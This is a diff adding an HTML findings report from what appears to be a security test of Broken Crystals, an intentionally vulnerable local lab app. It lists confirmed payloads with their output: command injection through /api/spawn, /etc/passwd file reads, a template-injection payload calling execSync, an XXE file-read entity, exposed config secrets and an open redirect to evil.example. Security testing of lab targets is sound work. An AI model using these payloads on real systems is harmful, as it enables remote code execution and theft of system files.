@@ -1,0 +1,91 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><title>Broken Crystals PoC</title>
+<style>
+  body { background:#101418; color:#e6edf3; font:14px/1.5 system-ui,sans-serif;
+         margin:0; padding:32px; }
+  h1 { margin:0 0 4px; font-size:26px; }
+  .sub { color:#9aa7b4; margin-bottom:22px; }
+  .card { background:#161b22; border:1px solid #30363d; border-radius:8px;
+           padding:14px 16px; margin:12px 0; }
+  .card.critical { border-left:5px solid #f85149; }
+  .card.high { border-left:5px solid #d29922; }
+  .row { display:flex; align-items:center; gap:10px; }
+  .badge { font-weight:700; font-size:11px; padding:2px 7px; border-radius:4px; }
+  .badge.critical { background:#f85149; color:#fff; }
+  .badge.high { background:#d29922; color:#000; }
+  .state { margin-left:auto; color:#3fb950; font-size:12px; font-weight:600; }
+  .meta { color:#9aa7b4; margin:6px 0; }
+  code { color:#79c0ff; }
+  pre { background:#0d1117; border:1px solid #21262d; border-radius:6px;
+         padding:10px; overflow:auto; white-space:pre-wrap; margin:8px 0 0; }
+  .req { color:#ffa657; max-height:90px; }
+  .out { max-height:150px; }
+</style></head><body>
+  <h1>Broken Crystals — unauthenticated lab findings</h1>
+  <div class="sub">Target: http://127.0.0.1:3000 &nbsp;|&nbsp; captured 2026-12-09 09:43:40
+    &nbsp;|&nbsp; local intentionally vulnerable lab</div>
+  
+        <section class="card critical">
+          <div class="row"><span class="badge critical">CRITICAL</span>
+            <strong>command_execution</strong><span class="state">CONFIRMED</span></div>
+          <div class="meta">GET <code>http://127.0.0.1:3000/api/spawn?command=id</code></div>
+          
+          <pre class="out">uid=1000(node) gid=1000(node) groups=1000(node)</pre>
+        </section>
+        <section class="card critical">
+          <div class="row"><span class="badge critical">CRITICAL</span>
+            <strong>command_passwd_read</strong><span class="state">CONFIRMED</span></div>
+          <div class="meta">GET <code>http://127.0.0.1:3000/api/spawn?command=cat%20/etc/passwd</code></div>
+          
+          <pre class="out">root:x:0:0:root:/root:/bin/bash</pre>
+        </section>
+        <section class="card critical">
+          <div class="row"><span class="badge critical">CRITICAL</span>
+            <strong>arbitrary_file_read</strong><span class="state">CONFIRMED</span></div>
+          <div class="meta">GET <code>http://127.0.0.1:3000/api/file?path=/etc/passwd&type=text/plain</code></div>
+          
+          <pre class="out">root:x:0:0:root:/root:/bin/bash</pre>
+        </section>
+        <section class="card critical">
+          <div class="row"><span class="badge critical">CRITICAL</span>
+            <strong>ssti_math</strong><span class="state">CONFIRMED</span></div>
+          <div class="meta">POST <code>http://127.0.0.1:3000/api/render</code></div>
+          <pre class="req">{{=7*7}}</pre>
+          <pre class="out">49</pre>
+        </section>
+        <section class="card critical">
+          <div class="row"><span class="badge critical">CRITICAL</span>
+            <strong>ssti_rce</strong><span class="state">CONFIRMED</span></div>
+          <div class="meta">POST <code>http://127.0.0.1:3000/api/render</code></div>
+          <pre class="req">{{= global.process.mainModule.require("child_process").execSync("id").toString() }}</pre>
+          <pre class="out">uid=1000(node) gid=1000(node) groups=1000(node)</pre>
+        </section>
+        <section class="card critical">
+          <div class="row"><span class="badge critical">CRITICAL</span>
+            <strong>xxe_file_read</strong><span class="state">CONFIRMED</span></div>
+          <div class="meta">POST <code>http://127.0.0.1:3000/api/metadata</code></div>
+          <pre class="req"><?xml version="1.0"?>
+<!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>
+<foo>&xxe;</foo></pre>
+          <pre class="out">tc/passwd">
+]>
+<foo>root:x:0:0:root:/root:/bin/bash
+daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+bin:x:2:2:bin:/bin:/usr/sbin/nologin
+sys:x:3:3:sys:/dev:/usr</pre>
+        </section>
+        <section class="card high">
+          <div class="row"><span class="badge high">HIGH</span>
+            <strong>secret_exposure</strong><span class="state">CONFIRMED</span></div>
+          <div class="meta">GET <code>http://127.0.0.1:3000/api/config</code></div>
+          
+          <pre class="out">{"awsBucket": "https://neuralegion-open-bucket.s3.amazonaws.com", "sql": "postgres://[REDACTED] ", "googlemaps": "[REDACTED_GOOGLE_KEY]"}</pre>
+        </section>
+        <section class="card high">
+          <div class="row"><span class="badge high">HIGH</span>
+            <strong>open_redirect</strong><span class="state">CONFIRMED</span></div>
+          <div class="meta">GET <code>http://127.0.0.1:3000/api/goto?url=https://evil.example</code></div>
+          
+          <pre class="out">Location: https://evil.example</pre>
+        </section>
+</body></html>
